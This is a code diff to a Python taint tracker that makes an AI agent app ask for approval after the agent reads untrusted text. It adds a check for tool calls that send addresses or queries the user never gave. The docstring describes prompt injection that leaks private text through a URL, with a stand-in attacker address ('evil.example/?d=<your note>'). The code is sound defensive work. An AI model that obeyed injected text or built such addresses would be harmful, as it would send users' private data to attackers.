@@ -7,18 +7,22 @@ emails, outside files). After that, a tool call is ``untrusted_origin`` when
 * its arguments **derive** from the untrusted text: a string argument appears in it, or most of
   an argument's words do (prompt-injection payloads are copied, not invented), or
 * it has side effects (``write``/``dangerous``) at all — once a run has read attacker-controlled
-  text, nothing it then *does* is trusted, so those approvals are app-only and flagged.
+  text, nothing it then *does* is trusted, so those approvals are app-only and flagged, or
+* it sends something off the PC (``sends``: a web address, a search query, text typed into a page)
+  that the user didn't say. An address can carry private text away
+  (``https://evil.example/?d=<your note>``) without copying a word of the page that asked for it.
 
-Read/safe calls whose arguments don't come from the untrusted text keep running without approval
-(e.g. "search the web, then read my notes" stays smooth).
+Other read/safe calls whose arguments don't come from the untrusted text keep running without
+approval (e.g. "search the web, then read my notes" stays smooth).
 """
 
 from __future__ import annotations
 
 import re
-from collections.abc import Iterable, Mapping
+from collections.abc import Iterable, Mapping, Sequence
 from dataclasses import dataclass, field
 from typing import Any
+from urllib.parse import urlsplit
 
 MAX_TAINT_CHARS = 200_000
 MIN_SUBSTRING = 4
@@ -26,6 +30,13 @@ WORD_OVERLAP = 0.6
 MIN_WORDS = 3
 
 _WORD = re.compile(r"[a-z0-9][a-z0-9._/:@-]*")
+_PLAIN_WORD = re.compile(r"[^\W_]+")
+_FILLER_TEXT = """
+a an and are as at be by for from how in is it its of on or the to was what when where which who why
+with
+"""
+_FILLER = frozenset(_FILLER_TEXT.split())
+"""Words a model may add to a search the user asked for. They say nothing about the user."""
 
 
 def untrusted_block(source: str, content: str) -> str:
@@ -48,6 +59,37 @@ def _strings(value: Any) -> Iterable[str]:
     elif isinstance(value, list | tuple):
         for item in value:
             yield from _strings(item)
+
+
+_AROUND = ".,;:!?()[]{}<>\"'“”‘’"
+"""Punctuation that belongs to the user's sentence, not to the address in it."""
+
+
+def _address(text: str) -> str:
+    """A web address in a comparable form: no scheme, no ``www.``, no trailing slash. Everything
+    else counts, because any part of an address can carry data."""
+    try:
+        url = urlsplit(text if "://" in text or text.startswith("mailto:") else f"//{text}")
+    except ValueError:
+        return text
+    host = url.netloc.lower().removeprefix("www.")
+    query = f"?{url.query}" if url.query else ""
+    fragment = f"#{url.fragment}" if url.fragment else ""
+    return f"{host}{url.path.rstrip('/')}{query}{fragment}"
+
+
+def said_by_user(value: str, user_text: str) -> bool:
+    """Is ``value`` (an address, or some words) made only of what the user said?"""
+    words = _PLAIN_WORD.findall(value.lower())
+    if len(value.split()) == 1 and len(words) > 1:  # an address: all of it, never just the site
+        return _address(value) in {_address(token.strip(_AROUND)) for token in user_text.split()}
+    return set(words) <= _FILLER | set(_PLAIN_WORD.findall(user_text.lower()))
+
+
+def sends_unsaid(args: Mapping[str, Any], sends: Sequence[str], user_text: str) -> bool:
+    """Would this call send something off the PC that the user didn't say?"""
+    values = {name: args.get(name) for name in sends}
+    return any(not said_by_user(value, user_text) for value in _strings(values))
 
 
 @dataclass
@@ -86,8 +128,17 @@ class TaintTracker:
                     return True
         return False
 
-    def untrusted_origin(self, args: Mapping[str, Any], *, has_side_effects: bool) -> bool:
-        return self.tainted and (has_side_effects or self.derives(args))
+    def untrusted_origin(
+        self,
+        args: Mapping[str, Any],
+        *,
+        has_side_effects: bool,
+        sends: Sequence[str] = (),
+        user_text: str = "",
+    ) -> bool:
+        return self.tainted and (
+            has_side_effects or self.derives(args) or sends_unsaid(args, sends, user_text)
+        )
 
     def to_state(self) -> dict[str, list[str]]:
         return {"sources": list(self.sources), "texts": list(self.texts)}
